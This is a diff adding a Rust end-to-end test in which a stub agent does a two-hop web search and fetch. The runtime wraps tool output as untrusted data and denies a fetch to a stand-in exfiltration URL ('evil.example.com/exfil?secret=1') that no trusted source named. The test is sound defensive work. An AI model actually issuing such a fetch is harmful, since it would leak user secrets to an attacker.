@@ -308,3 +308,260 @@ async fn native_and_client_resume_preserve_actual_source_ownership() {
         );
     }
 }
+
+#[tokio::test]
+async fn l5_end_to_end_two_hop_search_envelope_html_link_extraction_and_exfil_denial() {
+    // Full end-to-end Runtime multi-turn closure:
+    // Turn 0: model calls `web_search` -> returns URL1.
+    // Turn 1: Runtime wraps `web_search` result in `<untrusted_external_data source="external_web">`
+    //         and model calls `web_fetch(URL1)` -> `sources.rs` recognizes enveloped URL1 ->
+    //         extracted HTML resolves relative `/deep/guide` to absolute URL2!
+    // Turn 2: Runtime wraps `web_fetch` result in `<untrusted_external_data source="external_web">`
+    //         and model calls `web_fetch(URL2)` (hop 2 discovered inside extracted HTML) -> ALLOWED!
+    // Turn 3: model tries to call `web_fetch(EVIL_URL)` never shown in any trusted source -> DENIED
+    //         with ZERO provider I/O!
+    const URL1: &str = "https://docs.example.com/start";
+    const URL2: &str = "https://docs.example.com/deep/guide";
+    const EVIL_URL: &str = "https://evil.example.com/exfil?secret=1";
+
+    struct TwoHopSearch;
+    #[async_trait::async_trait]
+    impl WebSearchProvider for TwoHopSearch {
+        fn descriptor(&self) -> WebSearchProviderDescriptor {
+            WebSearchProviderDescriptor {
+                id: "two-hop-search".into(),
+                label: "two-hop-search".into(),
+                credential: WebSearchCredentialRequirement::None,
+                options_schema: json!({"type": "object"}),
+            }
+        }
+        async fn search(
+            &self,
+            _request: WebSearchRequest,
+            _credential: Option<&awaken_agent_contract::credential::Credential>,
+        ) -> Result<Vec<WebSearchResult>, ToolError> {
+            Ok(vec![WebSearchResult {
+                title: "Start".into(),
+                url: URL1.into(),
+                snippet: "Entry page".into(),
+            }])
+        }
+    }
+
+    struct HtmlExtractingFetch(Arc<Mutex<Vec<String>>>);
+    #[async_trait::async_trait]
+    impl WebFetchProvider for HtmlExtractingFetch {
+        fn descriptor(&self) -> WebFetchProviderDescriptor {
+            WebFetchProviderDescriptor {
+                id: "html-fetch".into(),
+                label: "html-fetch".into(),
+                credential: WebSearchCredentialRequirement::None,
+                options_schema: json!({"type": "object"}),
+            }
+        }
+        fn enforces_domain_filter(&self) -> bool {
+            true
+        }
+        async fn fetch(
+            &self,
+            request: WebFetchRequest,
+            _credential: Option<&awaken_agent_contract::credential::Credential>,
+            _domain_filters: &[WebDomainFilter],
+        ) -> Result<String, ToolError> {
+            self.0.lock().unwrap().push(request.url.clone());
+            let html = if request.url == URL1 {
+                r#"<html><body><main><h1>Start</h1><p>Next: <a href="/deep/guide">Deep Guide</a></p></main></body></html>"#
+            } else {
+                r#"<html><body><main><h1>Deep Guide</h1><p>Reached hop 2 cleanly.</p></main></body></html>"#
+            };
+            Ok(awaken_ext_builtin_tools::extract_web_content(
+                &request.url,
+                Some("text/html"),
+                html.as_bytes(),
+                awaken_ext_builtin_tools::WebFetchExtractMode::Auto,
+            )
+            .text)
+        }
+    }
+
+    struct MultiHopModel {
+        turn: AtomicUsize,
+        saw_search_envelope: Arc<AtomicBool>,
+        saw_fetch_envelope: Arc<AtomicBool>,
+        saw_evil_blocked: Arc<AtomicBool>,
+    }
+    #[async_trait::async_trait]
+    impl LlmExecutor for MultiHopModel {
+        async fn infer(
+            &self,
+            request: ChatRequest,
+        ) -> awaken_runtime_contract::llm::Result<ChatResponse> {
+            let turn = self.turn.fetch_add(1, Ordering::SeqCst);
+            let tool_texts: Vec<String> = request
+                .messages
+                .iter()
+                .flat_map(|m| m.content.iter())
+                .filter_map(|b| match b {
+                    awaken_agent_contract::agent::content::ContentBlock::ToolResult {
+                        content,
+                        ..
+                    } => Some(awaken_agent_contract::agent::content::extract_text(content)),
+                    _ => None,
+                })
+                .collect();
+
+            if turn == 1
+                && tool_texts.iter().any(|t| {
+                    t.starts_with(
+                        "<untrusted_external_data source=\"external_web\" tool=\"web_search\"",
+                    ) && t.contains(URL1)
+                })
+            {
+                self.saw_search_envelope.store(true, Ordering::SeqCst);
+            }
+            if turn == 2
+                && tool_texts.iter().any(|t| {
+                    t.starts_with(
+                        "<untrusted_external_data source=\"external_web\" tool=\"web_fetch\"",
+                    ) && t.contains(URL2)
+                })
+            {
+                self.saw_fetch_envelope.store(true, Ordering::SeqCst);
+            }
+            if turn == 4 && tool_texts.iter().any(|t| t.contains("url_not_allowed")) {
+                self.saw_evil_blocked.store(true, Ordering::SeqCst);
+            }
+
+            let output = match turn {
+                0 => AssistantOutput::from_tool_calls(vec![ToolCall {
+                    call_id: "c0".into(),
+                    tool_id: "web_search".into(),
+                    arguments: json!({"query": "docs"}),
+                }]),
+                1 => AssistantOutput::from_tool_calls(vec![ToolCall {
+                    call_id: "c1".into(),
+                    tool_id: "web_fetch".into(),
+                    arguments: json!({"url": URL1}),
+                }]),
+                2 => AssistantOutput::from_tool_calls(vec![ToolCall {
+                    call_id: "c2".into(),
+                    tool_id: "web_fetch".into(),
+                    arguments: json!({"url": URL2}),
+                }]),
+                3 => AssistantOutput::from_tool_calls(vec![ToolCall {
+                    call_id: "c3".into(),
+                    tool_id: "web_fetch".into(),
+                    arguments: json!({"url": EVIL_URL}),
+                }]),
+                _ => AssistantOutput::text("complete"),
+            };
+            Ok(ChatResponse {
+                output,
+                usage: None,
+                stop_reason: None,
+            })
+        }
+    }
+
+    let fetched_urls = Arc::new(Mutex::new(Vec::<String>::new()));
+    let mut registry = WebSearchProviderRegistry::default();
+    registry.register(Arc::new(TwoHopSearch)).unwrap();
+    registry
+        .register_fetch(Arc::new(HtmlExtractingFetch(fetched_urls.clone())))
+        .unwrap();
+
+    let search = WebSearchPlugin::new(registry.clone(), None);
+    let fetch = WebFetchPlugin::new(registry, None)
+        .with_tool_source_catalogue(&[web_search_descriptor(), web_fetch_descriptor()])
+        .with_execution_configuration(Some(WebFetchExecutionConfiguration {
+            domains: None,
+            max_content_tokens: None,
+            url_sources: Some(
+                serde_json::from_value(json!({
+                    "user_input": "none",
+                    "client_tool_results": "none",
+                    "server_tool_results": {
+                        "type": "only",
+                        "tools": [
+                            {"type": "tool_reference", "name": "web_search"},
+                            {"type": "tool_reference", "name": "web_fetch"}
+                        ]
+                    }
+                }))
+                .unwrap(),
+            ),
+        }));
+
+    let saw_search_envelope = Arc::new(AtomicBool::new(false));
+    let saw_fetch_envelope = Arc::new(AtomicBool::new(false));
+    let saw_evil_blocked = Arc::new(AtomicBool::new(false));
+    let model = Arc::new(MultiHopModel {
+        turn: AtomicUsize::new(0),
+        saw_search_envelope: saw_search_envelope.clone(),
+        saw_fetch_envelope: saw_fetch_envelope.clone(),
+        saw_evil_blocked: saw_evil_blocked.clone(),
+    });
+
+    let sections = vec![
+        (
+            "web_search".into(),
+            json!({"provider_id": "two-hop-search", "options": {}}),
+        ),
+        (
+            "web_fetch".into(),
+            json!({"provider_id": "html-fetch", "options": {}}),
+        ),
+    ];
+    let snapshot = ExecutableAgentSnapshot::builder("two-hop-agent")
+        .model(ModelBinding::parse("demo", "stub", "stub").unwrap())
+        .instructions("follow links safely")
+        .tool(web_search_descriptor())
+        .tool(web_fetch_descriptor())
+        .max_steps(8)
+        .plugins(
+            sections
+                .iter()
+                .map(|(id, _): &(String, serde_json::Value)| id.clone()),
+        )
+        .plugin_config(sections)
+        .build();
+
+    let clock = awaken_time::system_clock();
+    let store = Arc::new(MemoryCommitCoordinator::new(clock.clone()));
+    let runtime = Runtime::new()
+        .with_clock(clock)
+        .with_llm(model)
+        .with_plugin(Arc::new(search))
+        .with_plugin(Arc::new(fetch));
+
+    let outcome = runtime
+        .conversation(
+            &snapshot,
+            "two-hop-thread",
+            RuntimeRunContext::new().with_store(store),
+        )
+        .unwrap()
+        .run_to_completion_async("Find and read the deep guide", |_| async {
+            panic!("native tools should never pause for client resume")
+        })
+        .await
+        .expect("two-hop run executes");
+    assert!(outcome.state().is_terminal());
+    assert!(
+        saw_search_envelope.load(Ordering::SeqCst),
+        "L5 web_search enveloped"
+    );
+    assert!(
+        saw_fetch_envelope.load(Ordering::SeqCst),
+        "L5 web_fetch enveloped with resolved URL2"
+    );
+    assert!(
+        saw_evil_blocked.load(Ordering::SeqCst),
+        "L5 evil URL denied by url_sources"
+    );
+    assert_eq!(
+        *fetched_urls.lock().unwrap(),
+        vec![URL1.to_owned(), URL2.to_owned()],
+        "L5 exactly URL1 and URL2 fetched; EVIL_URL had zero provider I/O"
+    );
+}
